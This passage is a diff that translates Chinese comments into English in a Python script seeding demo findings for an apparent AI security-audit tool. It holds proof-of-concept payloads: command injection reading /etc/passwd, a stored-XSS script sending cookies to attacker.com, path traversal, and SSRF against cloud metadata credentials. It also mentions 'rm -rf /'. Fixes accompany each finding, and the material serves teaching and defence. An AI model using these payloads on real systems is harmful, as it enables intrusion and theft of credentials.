     cmd = f"tar -czf {backup_path} /data/"
-    os.system(cmd)  # 命令注入风险
+    os.system(cmd)  # Command injection risk
     return backup_path''',
-            "source": "filename 参数",
+            "source": "filename parameters",
             "sink": "os.system(cmd)",
             "dataflow_path": [
-                {"step": 1, "location": "line 34", "description": "filename 参数从外部传入"},
-                {"step": 2, "location": "line 36", "description": "filename 拼接到 shell 命令"},
-                {"step": 3, "location": "line 37", "description": "命令通过 os.system() 执行"},
+                {"step": 1, "location": "line 34", "description": "filename Parameters are passed in from outside"},
+                {"step": 2, "location": "line 36", "description": "filename Spliced to shell command"},
+                {"step": 3, "location": "line 37", "description": "command passed os.system() execute"},
             ],
             "status": FindingStatus.VERIFIED,
             "is_verified": True,
-            "verification_method": "沙箱验证 - 成功执行任意命令",
+            "verification_method": "Sandbox verification - Successfully execute any command",
             "verification_result": {"success": True, "payload": "; id; whoami", "output": "uid=1000(www-data)"},
             "has_poc": True,
             "poc_code": '''import requests
 
-# 命令注入 PoC
+# command injection PoC
 target_url = "http://target.com/api/backup"
 
-# Payload: 注入系统命令
+# Payload: Inject system commands
 payload = "test; id; cat /etc/passwd"
 
 response = requests.post(target_url, json={"filename": payload})
 print(f"Response: {response.text}")
 
-# 预期结果：服务器执行 id 和 cat /etc/passwd 命令''',
-            "poc_description": "通过在 filename 参数中注入分号和系统命令，在服务器上执行任意代码",
+# Expected result: server execution id and cat /etc/passwd command''',
+            "poc_description": "by in filename Inject semicolons and system commands into parameters to execute arbitrary code on the server",
             "poc_steps": [
-                "构造恶意 filename: test; id; cat /etc/passwd",
-                "发送请求到 /api/backup 接口",
-                "观察服务器响应或日志中的命令执行结果",
+                "construct malicious filename: test; id; cat /etc/passwd",
+                "Send request to /api/backup interface",
+                "Observe command execution results in server responses or logs",
             ],
-            "suggestion": "避免使用 os.system()，改用 subprocess 模块并禁用 shell=True，对用户输入进行严格的白名单验证",
+            "suggestion": "avoid using os.system(), use subprocess module and disable shell=True, perform strict whitelist validation on user input",
             "fix_code": '''import subprocess
 import re
 
 def create_backup(filename):
-    """创建备份文件 - 安全版本"""
-    # 修复：验证文件名只包含安全字符
+    """Create backup file - Safe version"""
+    # Fix: Verify filenames contain only safe characters
     if not re.match(r'^[a-zA-Z0-9_-]+$', filename):
         raise ValueError("Invalid filename")
 
     backup_path = f"/backups/{filename}.tar.gz"
-    # 修复：使用 subprocess 并传递参数列表
+    # Fix: Use subprocess and pass the parameter list
     subprocess.run(
         ["tar", "-czf", backup_path, "/data/"],
         check=True,
-        shell=False  # 禁用shell
+        shell=False  # Disableshell
     )
     return backup_path''',
-            "fix_description": "1) 使用正则表达式验证文件名只包含安全字符 2) 使用 subprocess.run() 替代 os.system() 3) 禁用 shell 模式，将参数作为列表传递",
+            "fix_description": "1) Verify that filenames contain only safe characters using regular expressions 2) Use subprocess.run() substitute os.system() 3) Disable shell mode, passing arguments as a list",
             "references": [
                 {"type": "CWE", "id": "CWE-78", "url": "https://cwe.mitre.org/data/definitions/78.html"},
                 {"type": "OWASP", "id": "A03:2021", "url": "https://owasp.org/Top10/A03_2021-Injection/"},
             ],
-            "ai_explanation": "这是一个严重的命令注入漏洞。os.system() 函数会通过 shell 执行命令，当用户输入被直接拼接到命令字符串中时，攻击者可以使用 shell 的特殊字符（如 ;、|、&&）来注入额外的命令。",
+            "ai_explanation": "This is a serious command injection vulnerability.os.system() function will pass shell Executing a command, when user input is spliced directly into the command string, an attacker can use shell special characters (such as ;,|,&&) to inject additional commands.",
             "ai_confidence": 0.99,
-            "xai_what": "命令注入允许攻击者在目标系统上执行任意操作系统命令。",
-            "xai_why": "该漏洞存在是因为用户输入直接拼接到 shell 命令中，没有进行任何过滤或转义。",
-            "xai_how": "攻击者可以在 filename 参数中输入 ; rm -rf / 来删除服务器文件，或执行反弹 shell 获取服务器控制权。",
-            "xai_impact": "完全的服务器控制权，包括：读取敏感文件、安装后门、横向移动、数据窃取、服务中断等。",
+            "xai_what": "Command injection allows an attacker to execute arbitrary operating system commands on the target system.",
+            "xai_why": "The vulnerability exists because user input is spliced directly into shell In the command, no filtering or escaping is done.",
+            "xai_how": "An attacker can filename Enter parameters ; rm -rf / to delete server files, or perform a rebound shell Get control of the server.",
+            "xai_impact": "Complete server control, including: reading sensitive files, installing backdoors, lateral movement, data theft, service interruption, etc.",
             "cvss_score": 10.0,
             "cvss_vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:H/A:H",
             "tags": ["owasp-top10", "injection", "rce", "critical"],
@@ -778,8 +778,8 @@ def create_backup(filename):
         {
             "vulnerability_type": VulnerabilityType.XSS,
             "severity": VulnerabilitySeverity.HIGH,
-            "title": "评论功能存在存储型 XSS 漏洞",
-            "description": "用户提交的评论内容在展示时未经 HTML 转义直接渲染，攻击者可以在评论中注入恶意 JavaScript 代码，当其他用户查看评论时会执行这些代码。",
+            "title": "The comment function has a storage type XSS loopholes",
+            "description": "User-submitted review content is displayed without HTML Escaped rendering allows attackers to inject malicious content into comments JavaScript Code that is executed when other users view the comment.",
             "file_path": "app/templates/comment.html",
             "line_start": 28,
             "line_end": 32,
@@ -788,49 +788,49 @@ def create_backup(filename):
     {% for comment in comments %}
     <div class="comment-item">
         <p class="comment-content">{{ comment.content | safe }}</p>
-        <!-- 危险：使用 safe 过滤器禁用了自动转义 -->
+        <!-- Danger: use safe Filter has auto-escaping disabled -->
     </div>
     {% endfor %}
 </div>''',
-            "source": "comment.content (用户提交的评论)",
+            "source": "comment.content (User submitted comments)",
             "sink": "{{ comment.content | safe }}",
             "status": FindingStatus.VERIFIED,
             "is_verified": True,
-            "verification_method": "沙箱验证 - XSS payload 成功执行",
+            "verification_method": "Sandbox verification - XSS payload successfully executed",
             "verification_result": {"success": True, "payload": "<script>alert('XSS')</script>"},
             "has_poc": True,
             "poc_code": """import requests
 
-# 存储型 XSS PoC
+# storage type XSS PoC
 target_url = "http://target.com/api/comment"
 
-# Payload: 窃取用户 Cookie
+# Payload: steal users Cookie
 payload = '<script>fetch("https://attacker.com/steal?cookie="+document.cookie)</script>'
 
 response = requests.post(target_url, json={"content": payload})
 print(f"Comment posted: {response.status_code}")
 
-# 当其他用户访问评论页面时，恶意脚本会自动执行""",
-            "poc_description": "通过在评论中注入 JavaScript 代码，当其他用户查看页面时窃取其 Cookie",
-            "suggestion": "移除 safe 过滤器，让 Jinja2 自动转义 HTML 特殊字符",
+# The malicious script is automatically executed when other users visit the comment page""",
+            "poc_description": "By injecting in comments JavaScript code that steals the page when other users view it Cookie",
+            "suggestion": "Remove safe filter, let Jinja2 auto-escaping HTML special characters",
             "fix_code": '''<div class="comment-list">
     {% for comment in comments %}
     <div class="comment-item">
-        <!-- 修复：移除 safe 过滤器，使用自动转义 -->
+        <!-- Fix: remove safe filter, use auto-escaping -->
         <p class="comment-content">{{ comment.content }}</p>
     </div>
     {% endfor %}
 </div>''',
-            "fix_description": "移除 | safe 过滤器，让 Jinja2 模板引擎自动对用户内容进行 HTML 转义",
+            "fix_description": "Remove | safe filter, let Jinja2 The template engine automatically processes user content HTML escape",
             "references": [
                 {"type": "CWE", "id": "CWE-79", "url": "https://cwe.mitre.org/data/definitions/79.html"},
                 {"type": "OWASP", "id": "A03:2021", "url": "https://owasp.org/Top10/A03_2021-Injection/"},
             ],
             "ai_confidence": 0.96,
-            "xai_what": "存储型 XSS 是指恶意脚本被永久存储在目标服务器上，当用户访问包含该脚本的页面时会自动执行。",
-            "xai_why": "该漏洞存在是因为模板使用了 safe 过滤器，禁用了 Jinja2 的自动 HTML 转义功能。",
-            "xai_how": "攻击者提交包含 <script> 标签的评论，当其他用户浏览评论时，恶意脚本会在其浏览器中执行。",
-            "xai_impact": "会话劫持、钓鱼攻击、恶意重定向、键盘记录、加密货币挖矿等。",
+            "xai_what": "storage type XSS It means that the malicious script is permanently stored on the target server and will be automatically executed when the user accesses the page containing the script.",
+            "xai_why": "The vulnerability exists because the template uses safe filter, disabled Jinja2 of automatic HTML Escape function.",
+            "xai_how": "The attacker's submission contains <script> Tags comments, when other users browse the comments, the malicious script will be executed in their browsers.",
+            "xai_impact": "Session hijacking, phishing attacks, malicious redirects, keylogging, cryptocurrency mining, etc.",
             "cvss_score": 8.1,
             "cvss_vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:U/C:H/I:H/A:N",
             "tags": ["owasp-top10", "xss", "stored-xss", "frontend"],
@@ -838,8 +838,8 @@ print(f"Comment posted: {response.status_code}")
         {
             "vulnerability_type": VulnerabilityType.PATH_TRAVERSAL,
             "severity": VulnerabilitySeverity.HIGH,
-            "title": "文件下载接口存在路径遍历漏洞",
-            "description": "文件下载接口直接使用用户提供的文件名参数构建文件路径，没有验证路径是否在允许的目录范围内，攻击者可以使用 ../ 序列访问任意文件。",
+            "title": "There is a path traversal vulnerability in the file download interface",
+            "description": "The file download interface directly uses the file name parameters provided by the user to construct the file path without verifying whether the path is within the allowed directory range. Attackers can use ../ Serial access to arbitrary files.",
             "file_path": "app/routes/download.py",
             "line_start": 18,
             "line_end": 26,
@@ -847,7 +847,7 @@ print(f"Comment posted: {response.status_code}")
             "code_snippet": '''@app.route('/api/download')
 def download_file():
     filename = request.args.get('file')
-    # 危险：直接拼接用户输入构建路径
+    # Danger: Directly splicing user-input build paths
     file_path = os.path.join('/uploads/', filename)
 
     if os.path.exists(file_path):
@@ -857,20 +857,20 @@ def download_file():
             "sink": "send_file(file_path)",
             "status": FindingStatus.VERIFIED,
             "is_verified": True,
-            "verification_method": "沙箱验证 - 成功读取 /etc/passwd",
+            "verification_method": "Sandbox verification - Read successfully /etc/passwd",
             "verification_result": {"success": True, "payload": "../../../etc/passwd", "file_read": True},
             "has_poc": True,
             "poc_code": '''import requests
 
-# 路径遍历 PoC
+# path traversal PoC
 target_url = "http://target.com/api/download"
 
-# Payload: 读取系统敏感文件
+# Payload: Read sensitive system files
 payload = "../../../etc/passwd"
 
 response = requests.get(target_url, params={"file": payload})
 print(f"File content:\\n{response.text}")''',
-            "suggestion": "使用 os.path.realpath() 解析路径后验证是否在允许的目录内",
+            "suggestion": "Use os.path.realpath() After parsing the path, verify whether it is within the allowed directory",
             "fix_code": '''import os
 from pathlib import Path
 
@@ -880,10 +880,10 @@ UPLOAD_DIR = Path('/uploads/').resolve()
 def download_file():
     filename = request.args.get('file')
 
-    # 修复：解析真实路径并验证
+    # Fix: parse real path and verify
     file_path = (UPLOAD_DIR / filename).resolve()
 
-    # 确保文件在允许的目录内
+    # Make sure the file is in an allowed directory
     if not str(file_path).startswith(str(UPLOAD_DIR)):
         return "Access denied", 403
 
@@ -901,8 +901,8 @@ def download_file():
         {
             "vulnerability_type": VulnerabilityType.SSRF,
             "severity": VulnerabilitySeverity.HIGH,
-            "title": "代理接口存在 SSRF 漏洞",
-            "description": "代理接口接受用户提供的 URL 并发起请求，没有验证目标地址，攻击者可以利用此漏洞访问内网资源或云元数据服务。",
+            "title": "Proxy interface exists SSRF loopholes",
+            "description": "The proxy interface accepts user-provided URL And initiate a request without verifying the target address. An attacker can use this vulnerability to access intranet resources or cloud metadata services.",
             "file_path": "app/routes/proxy.py",
             "line_start": 42,
             "line_end": 50,
@@ -910,25 +910,25 @@ def download_file():
             "code_snippet": '''@app.route('/api/proxy')
 def proxy_request():
     target_url = request.args.get('url')
-    # 危险：直接请求用户提供的 URL
+    # Danger: Directly requesting user-provided URL
     response = requests.get(target_url)
     return response.content''',
             "source": "request.args.get('url')",
             "sink": "requests.get(target_url)",
             "status": FindingStatus.VERIFIED,
             "is_verified": True,
-            "verification_method": "沙箱验证 - 成功访问内网元数据服务",
+            "verification_method": "Sandbox verification - Successfully accessed intranet metadata service",
             "verification_result": {"success": True, "payload": "http://169.254.169.254/latest/meta-data/"},
             "has_poc": True,
             "poc_code": '''import requests
 
-# SSRF PoC - 访问 AWS 元数据
+# SSRF PoC - visit AWS Metadata
 target_url = "http://target.com/api/proxy"
 payload = "http://169.254.169.254/latest/meta-data/iam/security-credentials/"
 
 response = requests.get(target_url, params={"url": payload})
 print(f"AWS Credentials:\\n{response.text}")''',
-            "suggestion": "实现 URL 白名单验证，禁止访问内网地址和元数据服务",
+            "suggestion": "realize URL Whitelist verification, prohibiting access to intranet addresses and metadata services",
             "fix_code": '''from urllib.parse import urlparse
 import ipaddress
 
@@ -937,15 +937,15 @@ ALLOWED_HOSTS = ['api.example.com', 'cdn.example.com']
 def is_safe_url(url):
     parsed = urlparse(url)
 
-    # 检查协议
+    # Check protocol
     if parsed.scheme not in ['http', 'https']:
         return False
 
-    # 检查是否在白名单
+    # Check if it is in the whitelist
     if parsed.hostname not in ALLOWED_HOSTS:
         return False
 
-    # 检查是否为内网地址
+    # Check whether it is an intranet address
     try:
         ip = ipaddress.ip_address(parsed.hostname)
         if ip.is_private or ip.is_loopback:
@@ -976,27 +976,27 @@ def proxy_request():
         {
             "vulnerability_type": VulnerabilityType.HARDCODED_SECRET,
             "severity": VulnerabilitySeverity.MEDIUM,
-            "title": "发现硬编码的 API 密钥（误报）",
-            "description": "在配置文件中发现硬编码的 API 密钥，经验证为示例配置模板中的占位符。",
+            "title": "Hardcoded found API Key (false positive)",
+            "description": "Found hardcoded in config file API Key, verified as a placeholder in the sample configuration template.",
             "file_path": "app/config.py.example",
             "line_start": 15,
             "line_end": 18,
-            "code_snippet": '''# 示例配置文件 - 请复制为 config.py 并替换实际值
-API_KEY = "your-api-key-here"  # 请替换为实际密钥
-SECRET_KEY = "change-this-secret"  # 请替换为随机字符串''',
+            "code_snippet": '''# Sample configuration file - Please copy as config.py and replace the actual value
+API_KEY = "your-api-key-here"  # Please replace with actual key
+SECRET_KEY = "change-this-secret"  # Please replace with a random string''',
             "status": FindingStatus.FALSE_POSITIVE,
             "is_verified": False,
-            "verification_method": "代码审查 - 确认为示例配置模板",
+            "verification_method": "code review - Confirm template configuration for example",
             "verification_result": {"is_example": True, "reason": "File is .example template, not production config"},
-            "suggestion": "确保 .example 文件不被误用，在 .gitignore 中排除实际配置文件",
+            "suggestion": "ensure .example Files are not misused, in .gitignore Exclude actual configuration files from",
             "ai_confidence": 0.85,
             "tags": ["false-positive", "configuration"],
         },
         {
             "vulnerability_type": VulnerabilityType.WEAK_CRYPTO,
             "severity": VulnerabilitySeverity.MEDIUM,
-            "title": "使用不安全的 MD5 哈希算法存储密码",
-            "description": "密码哈希使用了已被破解的 MD5 算法，没有使用盐值，容易受到彩虹表攻击和暴力破解。",
+            "title": "Use unsafe MD5 Hashing algorithm to store passwords",
+            "description": "The password hash uses a cracked MD5 The algorithm, which does not use salt, is vulnerable to rainbow table attacks and brute force cracking.",
             "file_path": "app/utils/crypto.py",
             "line_start": 8,
             "line_end": 12,
@@ -1004,16 +1004,16 @@ SECRET_KEY = "change-this-secret"  # 请替换为随机字符串''',
             "code_snippet": '''import hashlib
 
 def hash_password(password):
-    # 危险：使用不安全的 MD5 且无盐值
+    # Danger: Unsafe to use MD5 And no salt value
     return hashlib.md5(password.encode()).hexdigest()''',
             "status": FindingStatus.VERIFIED,
             "is_verified": True,
-            "verification_method": "代码审查 - 确认使用弱哈希算法",
-            "suggestion": "使用 bcrypt、Argon2 或 PBKDF2 等专门的密码哈希算法",
+            "verification_method": "code review - Confirm to use weak hashing algorithm",
+            "suggestion": "Use bcrypt,Argon2 or PBKDF2 Wait for specialized password hashing algorithms",
             "fix_code": '''import bcrypt
 
 def hash_password(password):
-    # 修复：使用 bcrypt 进行安全的密码哈希
+    # Fix: Use bcrypt Perform secure password hashing
     salt = bcrypt.gensalt(rounds=12)
     return bcrypt.hashpw(password.encode(), salt).decode()
 
@@ -1031,18 +1031,18 @@ def verify_password(password, hashed):
         {
             "vulnerability_type": "security_misconfiguration",
             "severity": VulnerabilitySeverity.LOW,
-            "title": "生产环境启用了调试模式",
-            "description": "Flask 应用在生产环境中启用了调试模式，可能泄露敏感信息和允许远程代码执行。",
+            "title": "Production environment has debug mode enabled",
+            "description": "Flask The application has debug mode enabled in a production environment, potentially exposing sensitive information and allowing remote code execution.",
             "file_path": "app/__init__.py",
             "line_start": 25,
             "line_end": 28,
-            "code_snippet": '''# 应用配置
+            "code_snippet": '''# Application configuration
 app = Flask(__name__)
-app.debug = True  # 警告：生产环境应禁用
-app.secret_key = 'development-key'  # 警告：应使用安全密钥''',
+app.debug = True  # WARNING: SHOULD BE DISABLED IN PRODUCTION ENVIRONMENTS
+app.secret_key = 'development-key'  # Warning: Security keys should be used''',
             "status": FindingStatus.NEEDS_REVIEW,
             "is_verified": False,
-            "suggestion": "在生产环境中禁用调试模式，使用环境变量配置",
+            "suggestion": "Disable debug mode in production environment, use environment variables to configure",
             "fix_code": '''import os
 
 app = Flask(__name__)
@@ -1108,25 +1108,25 @@ app.secret_key = os.environ.get('SECRET_KEY', os.urandom(24))''',
         db.add(finding)
 
     await db.flush()
-    print(f"✓ 创建了 {len(findings)} 个漏洞发现")
+    print(f" Created {len(findings)} Vulnerabilities discovered")
 
     return findings
 
 
 async def create_agent_tree_nodes(db: AsyncSession, task: AgentTask) -> list:
-    """创建 Agent 树节点"""
+    """create Agent tree node"""
 
     nodes_data = [
         {
             "agent_id": "orchestrator-001",
-            "agent_name": "主控 Agent",
+            "agent_name": "master control Agent",
             "agent_type": "orchestrator",
             "parent_agent_id": None,
             "depth": 0,
-            "task_description": "协调整体审计流程，分发子任务",
+            "task_description": "Coordinate the overall audit process and distribute subtasks",
             "knowledge_modules": ["security_patterns", "vulnerability_db"],
             "status": "completed",
-            "result_summary": "成功协调完成安全审计，发现 8 个漏洞",
+            "result_summary": "Successfully coordinated the completion of a security audit and discovered 8 loophole",
             "findings_count": 8,
             "iterations": 15,
             "tokens_used": 12500,
@@ -1135,14 +1135,14 @@ async def create_agent_tree_nodes(db: AsyncSession, task: AgentTask) -> list:
         },
         {
             "agent_id": "analyzer-sql-001",
-            "agent_name": "SQL 注入分析 Agent",
+            "agent_name": "SQL injection analysis Agent",
             "agent_type": "analyzer",
             "parent_agent_id": "orchestrator-001",
             "depth": 1,
-            "task_description": "检测和验证 SQL 注入漏洞",
+            "task_description": "Testing and verification SQL injection vulnerability",
             "knowledge_modules": ["sql_injection_patterns", "database_security"],
             "status": "completed",
-            "result_summary": "发现 1 个严重 SQL 注入漏洞并验证成功",
+            "result_summary": "discover 1 a serious SQL Inject vulnerability and verify successfully",
             "findings_count": 1,
             "iterations": 5,
             "tokens_used": 8200,
@@ -1151,14 +1151,14 @@ async def create_agent_tree_nodes(db: AsyncSession, task: AgentTask) -> list:
         },
         {
             "agent_id": "analyzer-xss-001",
-            "agent_name": "XSS 分析 Agent",
+            "agent_name": "XSS analysis Agent",
             "agent_type": "analyzer",
             "parent_agent_id": "orchestrator-001",
             "depth": 1,
-            "task_description": "检测和验证跨站脚本漏洞",
+            "task_description": "Detect and verify cross-site scripting vulnerabilities",
             "knowledge_modules": ["xss_patterns", "frontend_security"],
             "status": "completed",
-            "result_summary": "发现 1 个高危存储型 XSS 漏洞",
+            "result_summary": "discover 1 high-risk storage type XSS loopholes",
             "findings_count": 1,
             "iterations": 4,
             "tokens_used": 6800,
@@ -1167,14 +1167,14 @@ async def create_agent_tree_nodes(db: AsyncSession, task: AgentTask) -> list:
         },
         {
             "agent_id": "analyzer-cmd-001",
-            "agent_name": "命令注入分析 Agent",
+            "agent_name": "Command injection analysis Agent",
             "agent_type": "analyzer",
             "parent_agent_id": "orchestrator-001",
             "depth": 1,
-            "task_description": "检测操作系统命令注入漏洞",
+            "task_description": "Detect operating system command injection vulnerabilities",
             "knowledge_modules": ["command_injection_patterns", "shell_security"],
             "status": "completed",
-            "result_summary": "发现 1 个严重命令注入漏洞",
+            "result_summary": "discover 1 A serious command injection vulnerability",
             "findings_count": 1,
             "iterations": 4,
             "tokens_used": 7100,
@@ -1183,14 +1183,14 @@ async def create_agent_tree_nodes(db: AsyncSession, task: AgentTask) -> list:
         },
         {
             "agent_id": "verifier-001",
-            "agent_name": "沙箱验证 Agent",
+            "agent_name": "Sandbox verification Agent",
             "agent_type": "verifier",
             "parent_agent_id": "orchestrator-001",
             "depth": 1,
-            "task_description": "在隔离沙箱中验证漏洞可利用性",
+            "task_description": "Verify vulnerability exploitability in isolation sandbox",
             "knowledge_modules": ["exploitation_techniques", "poc_generation"],
             "status": "completed",
-            "result_summary": "验证 6 个漏洞，排除 1 个误报",
+            "result_summary": "Verify 6 loopholes, eliminate 1 false alarm",
             "findings_count": 6,
             "iterations": 8,
             "tokens_used": 11080,
@@ -1226,58 +1226,58 @@ async def create_agent_tree_nodes(db: AsyncSession, task: AgentTask) -> list:
         db.add(node)
 
     await db.flush()
-    print(f"✓ 创建了 {len(nodes)} 个 Agent 树节点")
+    print(f" Created {len(nodes)} a Agent tree node")
 
     return nodes
 
 
 async def main():
-    """主函数"""
+    """main function"""
     print("=" * 60)
-    print("创建 Agent 审计任务演示数据")
+    print("create Agent Audit task demo data")
     print("=" * 60)
 
-    # 创建数据库连接
+    # Create database connection
     engine = create_async_engine(settings.DATABASE_URL, echo=False, future=True)
     async_session = sessionmaker(engine, class_=AsyncSession, expire_on_commit=False)
 
     async with async_session() as db:
         try:
-            # 获取演示用户
+            # Get demo user
             result = await db.execute(select(User).where(User.email == "demo@example.com"))
             demo_user = result.scalars().first()
 
             if not demo_user:
-                print("❌ 未找到演示用户 (demo@example.com)")
-                print("请先运行应用初始化数据库")
+                print(" Demo user not found (demo@example.com)")
+                print("Please run the application to initialize the database first")
                 return
 
-            print(f"使用演示用户: {demo_user.email}")
+            print(f"Use demo users: {demo_user.email}")
 
-            # 创建或获取演示项目
+            # Create or get a demo project
             project = await get_or_create_demo_project(db, demo_user.id)
 
-            # 创建 Agent 任务
+            # create Agent Task
             task = await create_agent_demo_task(db, project, demo_user.id)
 
-            # 创建事件流
+            # Create an event stream
             await create_agent_events(db, task)
 
-            # 创建漏洞发现
+            # Create a vulnerability discovery
             await create_agent_findings(db, task)
 
-            # 创建 Agent 树节点
+            # create Agent tree node
             await create_agent_tree_nodes(db, task)
 
-            # 提交事务
+            # commit transaction
             await db.commit()
 
             print("=" * 60)
-            print("✅ Agent 演示数据创建完成！")
-            print(f"   任务 ID: {task.id}")
-            print(f"   项目: {project.name}")
-            print(f"   发现漏洞: {task.findings_count} 个")
-            print(f"   严重程度分布:")
+            print(" Agent Demo data created!")
+            print(f"   Task ID: {task.id}")
+            print(f"   Project: {project.name}")
+            print(f"   Discover vulnerabilities: {task.findings_count} a")
+            print(f"   severity distribution:")
             print(f"     - Critical: {task.critical_count}")
             print(f"     - High: {task.high_count}")
             print(f"     - Medium: {task.medium_count}")
@@ -1286,7 +1286,7 @@ async def main():
 
         except Exception as e:
             await db.rollback()
-            print(f"❌ 创建失败: {e}")
+            print(f" Creation failed: {e}")
             import traceback
             traceback.print_exc()
             raise
